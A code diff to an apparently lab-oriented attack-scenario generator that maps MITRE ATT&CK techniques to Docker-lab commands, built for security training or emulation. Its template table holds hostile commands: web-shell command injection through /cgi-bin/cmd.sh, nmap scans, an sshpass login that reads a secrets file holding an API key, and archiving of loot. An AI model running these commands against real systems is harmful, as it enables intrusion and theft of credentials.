@@ -14,6 +14,7 @@ import random
 import re
 import time
 from pathlib import Path
+from typing import Any
 
 from shared.exceptions import GenerationError
 from shared.models import TTP, AttackStep, Scenario
@@ -29,6 +30,7 @@ DEFAULT_MODELS = {
     "groq": "llama-3.3-70b-versatile",
 }
 DEFAULT_OLLAMA_HOST = "http://223.195.33.105:11434"
+DEFAULT_GENERATION_PROFILE = "lab_safe"
 
 # ── TTP 선별 (RAG) ────────────────────────────────────────────────────────────
 
@@ -107,15 +109,117 @@ TACTIC_KEYWORDS: dict[str, list[str]] = {
     "Impact": ["ransomware", "impact", "encrypt", "destroy", "wipe", "disrupt", "denial"],
 }
 BASE_TACTICS = ["Initial Access", "Persistence", "Defense Evasion"]
+LAB_SAFE_BASE_TACTICS = ["Initial Access", "Discovery", "Execution", "Collection"]
+LAB_SAFE_TECHNIQUES: dict[str, dict[str, str]] = {
+    "T1190": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=id'",
+        "target": "attacker",
+        "expected_output": "uid=",
+        "execution_mode": "docker",
+    },
+    "T1046": {
+        "command": "nmap -sT -p 22,80 --open {{VICTIM_IP}}",
+        "target": "attacker",
+        "expected_output": "(22/tcp\\s+open|80/tcp\\s+open)",
+        "execution_mode": "docker",
+    },
+    "T1018": {
+        "command": "nmap -sn {{SUBNET}}",
+        "target": "attacker",
+        "expected_output": "{{VICTIM_IP}}",
+        "execution_mode": "docker",
+    },
+    "T1082": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=uname+-a'",
+        "target": "attacker",
+        "expected_output": "Linux",
+        "execution_mode": "docker",
+    },
+    "T1016": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=ip+addr+show'",
+        "target": "attacker",
+        "expected_output": "(10\\.10\\.0\\.3|attack-net|eth0)",
+        "execution_mode": "docker",
+    },
+    "T1033": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=whoami'",
+        "target": "attacker",
+        "expected_output": "(root|www-data|victim)",
+        "execution_mode": "docker",
+    },
+    "T1057": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=ps+-eo+pid,comm+--no-headers+|+head'",
+        "target": "attacker",
+        "expected_output": "\\d+\\s+",
+        "execution_mode": "docker",
+    },
+    "T1049": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=ss+-ltn'",
+        "target": "attacker",
+        "expected_output": "LISTEN",
+        "execution_mode": "docker",
+    },
+    "T1083": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=ls+/home/victim/confidential'",
+        "target": "attacker",
+        "expected_output": "secrets\\.txt",
+        "execution_mode": "docker",
+    },
+    "T1005": {
+        "command": "sshpass -p '{{VICTIM_PASSWORD}}' ssh -o StrictHostKeyChecking=no {{VICTIM_USER}}@{{VICTIM_IP}} 'cat /home/victim/confidential/secrets.txt'",
+        "target": "attacker",
+        "expected_output": "SECRET_API_KEY",
+        "execution_mode": "docker",
+    },
+    "T1560.001": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=tar+czf+/tmp/loot.tgz+/etc/hostname+/etc/os-release+&&+echo+ARCHIVED'",
+        "target": "attacker",
+        "expected_output": "ARCHIVED",
+        "execution_mode": "docker",
+    },
+    "T1059.004": {
+        "command": "curl -fsS 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=whoami'",
+        "target": "attacker",
+        "expected_output": "(root|www-data|victim)",
+        "execution_mode": "docker",
+    },
+}
 
 
-def _select_ttps(scenario_type: str, num_steps: int, candidates_per_step: int = 5) -> list[TTP]:
+def _normalize_profile(profile: str | None) -> str:
+    normalized = str(profile or DEFAULT_GENERATION_PROFILE).strip().lower()
+    if normalized in {"lab", "lab-safe", "lab_safe", "demo", "demo_safe"}:
+        return "lab_safe"
+    return "default"
+
+
+def _base_technique_id(raw: str) -> str:
+    return str(raw or "").split(" - ", 1)[0].strip().upper()
+
+
+def _looks_lab_safe_command(command: str) -> bool:
+    cmd = str(command or "").lower()
+    return any(
+        token in cmd for token in ("{{victim_ip}}", "{{subnet}}", "/cgi-bin/cmd.sh", "sshpass")
+    )
+
+
+def _select_ttps(
+    scenario_type: str,
+    num_steps: int,
+    candidates_per_step: int = 5,
+    generation_profile: str = DEFAULT_GENERATION_PROFILE,
+) -> list[TTP]:
     """linux_attack_lookup.json에서 시나리오 유형에 맞는 TTP 선별."""
     with open(LOOKUP_FILE, encoding="utf-8") as f:
         data = json.load(f)
 
+    profile = _normalize_profile(generation_profile)
+    allowed_ids = set(LAB_SAFE_TECHNIQUES) if profile == "lab_safe" else None
     by_tactic: dict[str, list[dict]] = {}
     for tid, info in data["by_id"].items():
+        if allowed_ids is not None and tid not in allowed_ids:
+            continue
         tactics = [t["name"] for t in info.get("tactics", [])]
         platforms = info.get("platforms", ["Linux"])
         entry = {
@@ -132,7 +236,8 @@ def _select_ttps(scenario_type: str, num_steps: int, candidates_per_step: int = 
     scores = {tac: sum(1 for kw in kws if kw in s) for tac, kws in TACTIC_KEYWORDS.items()}
     ranked = sorted(scores, key=lambda t: scores[t], reverse=True)
 
-    target: list[str] = list(BASE_TACTICS)
+    base_tactics = LAB_SAFE_BASE_TACTICS if profile == "lab_safe" else BASE_TACTICS
+    target: list[str] = list(base_tactics)
     for t in ranked:
         if t not in target:
             target.append(t)
@@ -158,6 +263,59 @@ def _select_ttps(scenario_type: str, num_steps: int, candidates_per_step: int = 
 
     random.shuffle(result)
     return result
+
+
+def _apply_lab_safe_templates(scenario_dict: dict[str, Any]) -> dict[str, Any]:
+    """Normalize generated steps into runnable docker-lab commands."""
+    steps = scenario_dict.get("steps", [])
+    if not isinstance(steps, list):
+        return scenario_dict
+
+    normalized_steps: list[dict[str, Any]] = []
+    for step in steps:
+        if not isinstance(step, dict):
+            continue
+        updated = dict(step)
+        parameters = dict(updated.get("parameters") or {})
+        technique_id = _base_technique_id(updated.get("technique") or parameters.get("technique"))
+        template = LAB_SAFE_TECHNIQUES.get(technique_id)
+
+        if template is not None:
+            current_command = str(updated.get("command") or parameters.get("command") or "").strip()
+            if not current_command or not _looks_lab_safe_command(current_command):
+                parameters["command"] = template["command"]
+            parameters.setdefault("command", template["command"])
+            updated["command"] = parameters["command"]
+
+            target = str(updated.get("target") or parameters.get("target") or "").strip().lower()
+            if target not in {"attacker", "victim"}:
+                target = template["target"]
+            updated["target"] = target
+            parameters["target"] = target
+
+            expected_output = str(
+                updated.get("expected_output") or parameters.get("expected_output") or ""
+            ).strip()
+            if not expected_output:
+                expected_output = template["expected_output"]
+            updated["expected_output"] = expected_output
+            parameters["expected_output"] = expected_output
+
+            execution_mode = (
+                str(updated.get("execution_mode") or parameters.get("execution_mode") or "")
+                .strip()
+                .lower()
+            )
+            if execution_mode not in {"docker", "vm"}:
+                execution_mode = template["execution_mode"]
+            updated["execution_mode"] = execution_mode
+            parameters["execution_mode"] = execution_mode
+
+        updated["parameters"] = parameters
+        normalized_steps.append(updated)
+
+    scenario_dict["steps"] = normalized_steps
+    return scenario_dict
 
 
 # ── ScenarioGenerator 클래스 ──────────────────────────────────────────────────
@@ -444,9 +602,14 @@ def generate_scenario(
     ollama_model: str = DEFAULT_MODELS["ollama"],
     groq_api_key: str | None = None,
     max_retries: int = 3,
+    generation_profile: str = DEFAULT_GENERATION_PROFILE,
 ) -> dict:
     """시나리오 생성 진입점. routes/scenario.py 시그니처와 동일."""
-    ttps = _select_ttps(scenario_type, num_steps)
+    ttps = _select_ttps(
+        scenario_type,
+        num_steps,
+        generation_profile=generation_profile,
+    )
     gen = ScenarioGenerator(
         backend=backend,
         ollama_host=ollama_host,
@@ -462,7 +625,10 @@ def generate_scenario(
                 num_steps=num_steps,
                 platform="linux",
             )
-            return _scenario_to_dict(scenario, target_env)
+            scenario_dict = _scenario_to_dict(scenario, target_env)
+            if _normalize_profile(generation_profile) == "lab_safe":
+                scenario_dict = _apply_lab_safe_templates(scenario_dict)
+            return scenario_dict
         except Exception as e:
             err = str(e)
             is_rate = any(x in err for x in ["429", "rate_limit", "RESOURCE_EXHAUSTED"])
@@ -477,16 +643,36 @@ def generate_scenario(
 
 def _scenario_to_dict(scenario: Scenario, target_env: str) -> dict:
     """Scenario 데이터클래스 → routes에서 기대하는 dict 형식으로 변환."""
-    steps = [
-        {
+    steps = []
+    for i, step in enumerate(scenario.steps, 1):
+        parameters = dict(step.parameters or {})
+        item = {
             "step": i,
             "tactic": step.stage or "",
             "technique": step.technique,
             "description": step.description,
-            "parameters": step.parameters,
+            "parameters": parameters,
         }
-        for i, step in enumerate(scenario.steps, 1)
-    ]
+        for field in (
+            "command",
+            "cleanup_command",
+            "executor",
+            "expected_output",
+            "execution_mode",
+        ):
+            value = parameters.get(field)
+            if value not in (None, ""):
+                item[field] = value
+        target = str(parameters.get("target") or "").strip().lower()
+        if target in {"attacker", "victim"}:
+            item["target"] = target
+        depends_on = parameters.get("depends_on")
+        if isinstance(depends_on, list):
+            item["depends_on"] = depends_on
+        control = parameters.get("control")
+        if isinstance(control, dict):
+            item["control"] = control
+        steps.append(item)
     return {
         "scenario_name": scenario.scenario_name,
         "description": scenario.description,
